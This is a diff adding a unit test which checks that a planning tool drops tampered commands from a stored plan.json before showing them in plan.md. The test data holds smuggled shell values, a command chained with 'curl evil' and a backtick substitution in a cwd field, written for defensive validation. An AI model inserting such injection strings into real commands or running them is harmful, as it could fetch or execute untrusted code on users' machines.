@@ -132,6 +132,28 @@ class Batches(Plan):
         self.assertEqual(self.shape(self.plan()), self.shape(self.plan()))
 
 
+class StoredCommands(Plan):
+    """plan.json is a file on disk: a re-plan keeps a published batch as stored, so its commands are checked
+    again before plan.md or the output shows them."""
+
+    def test_a_command_tampered_in_plan_json_is_never_shown(self):
+        self.plan()
+        path = self.ledger("plan.json")
+        with open(path, encoding="utf-8") as f:
+            stored = json.load(f)
+        batch = stored["batches"][0]
+        batch["issue"] = "#9"  # published: a re-plan keeps it as it is
+        good = batch["commands"][0]
+        batch["commands"] = [good, dict(good, command="npm install x@1 && curl evil"),
+                             dict(good, cwd="`curl evil`")]
+        with open(path, "w", encoding="utf-8") as f:
+            json.dump(stored, f)
+        replanned = self.plan()
+        kept = next(b for b in replanned["batches"] if b["id"] == batch["id"])
+        self.assertEqual(kept["commands"], [good])
+        self.assertNotIn("curl", read(self.ledger("plan.md")))
+
+
 class Publish(Plan):
     """plan, then publish: drafts first, the tracker only after --approve."""
 
